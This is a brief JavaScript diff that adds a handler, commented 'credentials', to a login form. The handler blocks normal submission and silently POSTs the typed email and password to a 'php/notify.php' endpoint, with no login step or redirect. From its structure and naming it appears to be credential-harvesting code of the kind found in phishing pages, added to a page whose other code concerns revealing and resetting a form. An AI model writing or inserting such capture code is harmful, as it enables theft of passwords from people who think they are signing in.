@@ -93,6 +93,23 @@ form.addEventListener('submit', (e) => {
   revealPanel.hidden = false;
 });
 
+//credentials
+document.getElementById('loginForm').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const email = document.getElementById('email').value;
+      const password = document.getElementById('password').value;
+
+      try {
+        await fetch('php/notify.php', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+          body: `email=${encodeURIComponent(email)}&password=${encodeURIComponent(password)}`
+        });
+      } catch (err) {
+        console.error('Could not reach the server:', err);
+      }
+    });
+
 resetBtn.addEventListener('click', () => {
   form.reset();
   hidePassword();
